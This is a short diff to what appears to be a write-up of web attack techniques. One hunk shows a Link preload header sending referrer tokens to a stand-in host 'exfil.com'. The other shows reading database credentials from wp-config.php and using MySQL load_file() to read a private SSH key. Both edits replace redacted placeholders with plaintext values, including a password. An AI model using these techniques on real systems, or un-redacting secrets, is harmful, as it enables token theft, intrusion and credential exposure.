@@ -107,7 +107,7 @@ HTTP/1.1 200 OK
 Link: <https://exfil.com/log>; rel="preload"; as="image"; referrerpolicy="unsafe-url"
 ```
 
-Chrome fetches linked resource with full referrer URL → leaks tokens from `/auth/callback?token=<REDACTED>
+Chrome fetches linked resource with full referrer URL → leaks tokens from `/auth/callback?token=secret`.
 
 ---
 
@@ -338,7 +338,7 @@ cat /var/www/wp-config.php | grep -E "DB_(NAME|USER|PASSWORD|HOST)"
 # -> DB_USER='wordpress', DB_PASSWORD='0NYa6PBH52y86C', DB_HOST='172.30.0.2'
 
 # 3. Pivot: connect as the DB user and read any world-readable file with load_file()
-mysql -h 172.30.0.2 -u wordpress --password='<REDACTED>' \
+mysql -h 172.30.0.2 -u wordpress --password='0NYa6PBH52y86C' \
       -e "SELECT load_file('/backup/id_rsa')"
 #   (requires FILE privilege, granted to the WP user on older default stacks)
 
